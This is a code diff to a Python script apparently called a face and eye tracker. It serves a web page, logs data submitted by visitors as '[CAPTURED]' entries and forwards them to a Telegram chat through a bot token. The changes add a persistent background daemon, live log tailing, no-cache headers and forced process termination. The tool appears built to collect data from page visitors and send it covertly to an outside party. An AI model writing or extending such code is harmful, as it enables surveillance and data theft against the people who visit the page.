@@ -1,6 +1,7 @@
 import http.server
 import json
 import os
+import signal
 import subprocess
 import sys
 import threading
@@ -17,6 +18,8 @@ SESSION_ACTIVE = False
 PRINT_LOCK = threading.Lock()
 PID_FILE = os.path.expanduser("~/.codexbd_facetracker_8080.pid")
 LOG_FILE = os.path.expanduser("~/.codexbd_facetracker_8080.log")
+TAIL_STOP = threading.Event()
+TAIL_THREAD = None
 
 C_CYAN = "\033[96m"
 C_MINT = "\033[92m"
@@ -311,6 +314,22 @@ def log_line(msg):
         sys.stdout.flush()
 
 
+def write_bg_log(msg):
+    try:
+        with open(LOG_FILE, "a", encoding="utf-8") as lf:
+            lf.write(f"{msg}\n")
+            lf.flush()
+    except Exception:
+        pass
+
+
+def emit_event(msg):
+    if len(sys.argv) >= 4 and sys.argv[1] == "--bg-worker":
+        write_bg_log(msg)
+    else:
+        log_line(msg)
+
+
 def clear_screen():
     try:
         subprocess.run(["clear"], check=False)
@@ -400,6 +419,10 @@ def banner():
     print(f"{C_RESET}")
 
 
+class ReusableThreadingHTTPServer(http.server.ThreadingHTTPServer):
+    allow_reuse_address = True
+
+
 class Handler(http.server.BaseHTTPRequestHandler):
     def do_GET(self):
         global SESSION_ACTIVE
@@ -407,6 +430,7 @@ class Handler(http.server.BaseHTTPRequestHandler):
         body = HTML_PAGE.encode("utf-8")
         self.send_response(200)
         self.send_header("Content-Type", "text/html; charset=utf-8")
+        self.send_header("Cache-Control", "no-store, no-cache, must-revalidate")
         self.send_header("Content-Length", str(len(body)))
         self.end_headers()
         self.wfile.write(body)
@@ -418,7 +442,7 @@ class Handler(http.server.BaseHTTPRequestHandler):
 
         if self.path == "/api/leave":
             SESSION_ACTIVE = False
-            log_line(f"{C_AMBER}[SESSION CLEARED] Client exited UI. Localhost ONLINE.{C_RESET}")
+            emit_event(f"{C_AMBER}[SESSION CLEARED] Client exited UI. Localhost ONLINE.{C_RESET}")
             self.send_response(200)
             self.end_headers()
             self.wfile.write(b"OK")
@@ -430,7 +454,7 @@ class Handler(http.server.BaseHTTPRequestHandler):
                 sub = d.get("sub", "UNKNOWN")
                 fs = d.get("fs", "")
                 ep = d.get("ep", "")
-                log_line(f"{C_CYAN}[CAPTURED] {sub} | {fs} | {ep}{C_RESET}")
+                emit_event(f"{C_CYAN}[CAPTURED] {sub} | {fs} | {ep}{C_RESET}")
 
                 msg = (
                     "FACE & EYE TRACKER // CODEEX BD\n"
@@ -446,15 +470,15 @@ class Handler(http.server.BaseHTTPRequestHandler):
                     ok = bool(json.loads(resp.read().decode("utf-8")).get("ok"))
 
                 if ok:
-                    log_line(f"{C_MINT}[TELEGRAM SENT] Delivered -> {CHAT_ID} ({sub}){C_RESET}")
+                    emit_event(f"{C_MINT}[TELEGRAM SENT] Delivered -> {CHAT_ID} ({sub}){C_RESET}")
                 else:
-                    log_line(f"{C_RED}[TELEGRAM FAILED] Rejected{C_RESET}")
+                    emit_event(f"{C_RED}[TELEGRAM FAILED] Rejected{C_RESET}")
 
                 self.send_response(200 if ok else 502)
                 self.end_headers()
                 self.wfile.write(b'{"ok":true}' if ok else b'{"ok":false}')
             except Exception as e:
-                log_line(f"{C_RED}[RELAY ERROR] {e}{C_RESET}")
+                emit_event(f"{C_RED}[RELAY ERROR] {e}{C_RESET}")
                 self.send_response(500)
                 self.end_headers()
                 self.wfile.write(b'{"ok":false}')
@@ -488,21 +512,64 @@ def get_bg_pid():
     return None
 
 
+def start_bg_log_watcher():
+    global TAIL_THREAD
+    if TAIL_THREAD is not None and TAIL_THREAD.is_alive():
+        return
+    TAIL_STOP.clear()
+
+    def watch():
+        try:
+            pos = os.path.getsize(LOG_FILE) if os.path.isfile(LOG_FILE) else 0
+        except Exception:
+            pos = 0
+        while not TAIL_STOP.is_set():
+            try:
+                if os.path.isfile(LOG_FILE):
+                    size = os.path.getsize(LOG_FILE)
+                    if size < pos:
+                        pos = 0
+                    if size > pos:
+                        with open(LOG_FILE, "r", encoding="utf-8", errors="replace") as lf:
+                            lf.seek(pos)
+                            chunk = lf.read()
+                            pos = lf.tell()
+                        for line in chunk.splitlines():
+                            if line.strip():
+                                log_line(line.rstrip())
+            except Exception:
+                pass
+            time.sleep(0.5)
+
+    TAIL_THREAD = threading.Thread(target=watch, daemon=True)
+    TAIL_THREAD.start()
+
+
+def stop_bg_log_watcher():
+    TAIL_STOP.set()
+
+
 def start_bg_daemon(token, chat_id):
     global BOT_TOKEN, CHAT_ID, SERVER
     BOT_TOKEN = token
     CHAT_ID = chat_id
-    SERVER = http.server.ThreadingHTTPServer(("127.0.0.1", PORT), Handler)
+    SERVER = ReusableThreadingHTTPServer(("127.0.0.1", PORT), Handler)
     SERVER.serve_forever()
 
 
 def start_background_server():
     existing_pid = get_bg_pid()
     if existing_pid:
+        start_bg_log_watcher()
         print(f"{C_MINT}[BG LOCALHOST] Already ONLINE (PID {existing_pid}) -> http://127.0.0.1:{PORT}{C_RESET}")
         return True
 
     def launch():
+        try:
+            with open(LOG_FILE, "w", encoding="utf-8") as lf:
+                lf.write("")
+        except Exception:
+            pass
         with open(LOG_FILE, "a", encoding="utf-8") as lf:
             proc = subprocess.Popen(
                 [sys.executable, os.path.abspath(__file__), "--bg-worker", BOT_TOKEN, CHAT_ID],
@@ -521,17 +588,24 @@ def start_background_server():
 
     ok = animate_check("STARTING PERSISTENT BG DAEMON", launch, sec=0.9)
     if ok:
-        print(f"{C_BOLD}{C_MINT}[BG LOCALHOST] http://127.0.0.1:{PORT} (STAYS ALIVE ON SESSION CLOSE){C_RESET}")
+        start_bg_log_watcher()
+        print(f"{C_BOLD}{C_MINT}[BG LOCALHOST] http://127.0.0.1:{PORT} (LIVE LOGS ENABLED){C_RESET}")
     return ok
 
 
 def stop_background_server():
+    stop_bg_log_watcher()
     pid = get_bg_pid()
     if not pid:
         return False, "NOT RUNNING"
     try:
-        os.kill(pid, 15)
-        time.sleep(0.3)
+        os.kill(pid, signal.SIGTERM)
+        for _ in range(15):
+            if not is_pid_running(pid):
+                break
+            time.sleep(0.1)
+        if is_pid_running(pid):
+            os.kill(pid, signal.SIGKILL)
         if os.path.isfile(PID_FILE):
             os.remove(PID_FILE)
         return True, f"STOPPED PID {pid}"
@@ -545,20 +619,34 @@ def start_server():
         print(f"{C_MINT}[LOCALHOST] http://127.0.0.1:{PORT}{C_RESET}")
         return
     animate_check("BOOTING LOCALHOST DAEMON", lambda: (True, f"127.0.0.1:{PORT}"), sec=1.0)
-    SERVER = http.server.ThreadingHTTPServer(("127.0.0.1", PORT), Handler)
+    SERVER = ReusableThreadingHTTPServer(("127.0.0.1", PORT), Handler)
     threading.Thread(target=SERVER.serve_forever, daemon=True).start()
     print(f"{C_BOLD}{C_MINT}[LOCALHOST] http://127.0.0.1:{PORT}{C_RESET}")
 
 
 def stop_server():
     global SERVER
-    if SERVER is None:
-        print(f"{C_AMBER}[STANDBY] Foreground server is not running.{C_RESET}")
-        return
-    animate_check("TERMINATING LOCALHOST DAEMON", lambda: (True, "STOPPED"), sec=0.8)
-    SERVER.shutdown()
-    SERVER.server_close()
-    SERVER = None
+    stopped_any = False
+
+    if SERVER is not None:
+        animate_check("TERMINATING FG LOCALHOST DAEMON", lambda: (True, "STOPPED"), sec=0.6)
+        SERVER.shutdown()
+        SERVER.server_close()
+        SERVER = None
+        stopped_any = True
+
+    if get_bg_pid() is not None or os.path.isfile(PID_FILE):
+        ok, info = stop_background_server()
+        if ok:
+            print(f"{C_MINT}[BG STOPPED] {info}{C_RESET}")
+            stopped_any = True
+        else:
+            print(f"{C_RED}[BG STOP ERR] {info}{C_RESET}")
+
+    if not stopped_any:
+        print(f"{C_AMBER}[STANDBY] Server is already OFF.{C_RESET}")
+    else:
+        print(f"{C_BOLD}{C_MINT}[LOCALHOST OFF] Port {PORT} is now closed.{C_RESET}")
 
 
 def custom_shell():
@@ -617,8 +705,14 @@ def custom_shell():
                 CHAT_ID = c_in
         elif cmd == "cls":
             banner()
+            if get_bg_pid():
+                start_bg_log_watcher()
         elif cmd == "exit":
-            stop_server()
+            stop_bg_log_watcher()
+            if SERVER is not None:
+                SERVER.shutdown()
+                SERVER.server_close()
+                SERVER = None
             bg_pid = get_bg_pid()
             if bg_pid:
                 print(f"{C_MINT}[KEEP-ALIVE] Background server PID {bg_pid} remains active on http://127.0.0.1:{PORT}{C_RESET}")
@@ -635,6 +729,10 @@ if __name__ == "__main__":
 
     banner()
     animate_check("LOADING CORE MODULES", lambda: (True, "READY"), sec=0.9)
+
+    if get_bg_pid():
+        start_bg_log_watcher()
+        print(f"{C_MINT}[BG ACTIVE] Existing background server detected on http://127.0.0.1:{PORT} (live logs attached){C_RESET}")
 
     while True:
         BOT_TOKEN = input(f"{C_CYAN}[?] Bot Token : {C_RESET}").strip()
@@ -657,4 +755,3 @@ if __name__ == "__main__":
             print(f"{C_AMBER}[STANDBY] Type 'bg-start' or 'start' in codexbd-shell when ready.{C_RESET}")
 
     custom_shell()
-
